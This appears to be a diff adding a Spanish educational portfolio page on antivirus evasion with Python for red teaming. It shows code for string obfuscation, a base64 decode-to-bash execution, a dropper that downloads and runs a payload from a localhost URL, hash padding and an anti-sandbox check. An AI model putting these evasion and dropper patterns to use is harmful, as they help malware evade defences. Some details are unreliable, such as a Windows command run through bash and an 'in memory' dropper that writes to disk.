@@ -1,0 +1,103 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+  <meta charset="UTF-8">
+  <title>Evasión de Antivirus con Python (Red Team)</title>
+  <style>
+    body { font-family: 'Segoe UI', sans-serif; margin: 40px; background-color: #fefefe; color: #1c1c1c; line-height: 1.75; }
+    h1, h2, h3 { color: #880e4f; }
+    code { background: #f3f3f3; padding: 2px 6px; border-radius: 4px; font-family: monospace; }
+    pre { background: #f3f3f3; padding: 12px; border-left: 4px solid #880e4f; overflow-x: auto; border-radius: 5px; }
+    .highlight { background-color: #fce4ec; border-left: 5px solid #880e4f; padding: 15px; border-radius: 5px; margin-top: 20px; }
+    section { margin-bottom: 50px; }
+  </style>
+</head>
+<body>
+  <h1>Evasión de Antivirus con Python (Enfoque Red Team)</h1>
+  <p>Este documento educativo muestra cómo ciertos scripts en Python pueden ser usados para probar la evasión de detección de antivirus, con fines legales y éticos en entornos controlados de pentesting o red teaming.</p>
+
+  <section>
+    <h2>⚠️ Advertencia Ética</h2>
+    <p>Las técnicas presentadas deben usarse únicamente con fines educativos y en laboratorios controlados. Usar estos conocimientos con fines maliciosos es ilegal.</p>
+  </section>
+
+  <section>
+    <h2>1. ¿Cómo detectan los antivirus?</h2>
+    <ul>
+      <li>🧬 Firmas: secuencias de bytes específicas</li>
+      <li>🤖 Heurística: comportamiento sospechoso</li>
+      <li>📈 Análisis dinámico/sandboxing</li>
+    </ul>
+  </section>
+
+  <section>
+    <h2>2. Evasión básica con ofuscación</h2>
+    <p>Separar cadenas maliciosas o codificarlas evita que firmas estáticas las detecten:</p>
+    <pre><code>import os
+payload = "c" + "m" + "d.exe /c calc.exe"  # Evita detección directa de "cmd"
+os.system(payload)</code></pre>
+    <div class="highlight">🛡️ Esto evade firmas simples que buscan directamente <code>cmd.exe</code></div>
+  </section>
+
+  <section>
+    <h2>3. Codificación Base64</h2>
+    <pre><code>import base64, os
+
+comando = "cmd.exe /c calc.exe"
+encoded = base64.b64encode(comando.encode()).decode()
+decode_exec = f"echo {encoded} | base64 -d | bash"  # Para Linux
+os.system(decode_exec)</code></pre>
+    <div class="highlight">🔐 La codificación oculta el contenido del payload</div>
+  </section>
+
+  <section>
+    <h2>4. Uso de Python como dropper</h2>
+    <p>Descargar y ejecutar payloads desde una URL en memoria:</p>
+    <pre><code>import requests, tempfile, os
+url = "http://localhost:8000/payload.exe"
+res = requests.get(url)
+
+ruta = tempfile.mktemp(suffix=".exe")
+with open(ruta, "wb") as f:
+    f.write(res.content)
+os.system(ruta)</code></pre>
+    <div class="highlight">📥 Esto evita escribir el binario con nombre sospechoso como "meterpreter.exe"</div>
+  </section>
+
+  <section>
+    <h2>5. Evasión por firma (hash)</h2>
+    <p>Modificar el binario sin afectar su funcionalidad puede cambiar su hash y evadir detección.</p>
+    <pre><code>with open("malware.exe", "ab") as f:
+    f.write(b"\x00" * 100)</code></pre>
+    <div class="highlight">⚠️ Técnica usada para romper coincidencias por hash en AV</div>
+  </section>
+
+  <section>
+    <h2>6. Anti-sandbox (evasión de entornos virtuales)</h2>
+    <pre><code>import os
+if os.getenv("USERNAME") == "sandbox":
+    exit()
+
+# continúa con el payload...</code></pre>
+    <div class="highlight">🧪 Los entornos sandbox suelen tener nombres de usuario predecibles</div>
+  </section>
+
+  <section>
+    <h2>7. Compilación a EXE con pyinstaller</h2>
+    <p>Esto complica la ingeniería inversa y evita que scripts sean detectados como tal.</p>
+    <pre><code>pyinstaller --onefile evasor.py</code></pre>
+    <div class="highlight">📦 La ofuscación binaria puede ayudar a evitar detección por firmas</div>
+  </section>
+
+  <section>
+    <h2>8. Conclusión</h2>
+    <p>Python puede usarse para testear defensas antivirus desde el Red Team. Estas técnicas ayudan a mejorar defensas del Blue Team y son esenciales para pentesters éticos.</p>
+  </section>
+   <p><strong>
+© 2026 [sualba.dev] Todos los derechos reservados
+
+Este material forma parte de mi portfolio profesional y ha sido desarrollado como parte de mi formación en ciberseguridad. 
+</strong></p>
+
+</body>
+</html>
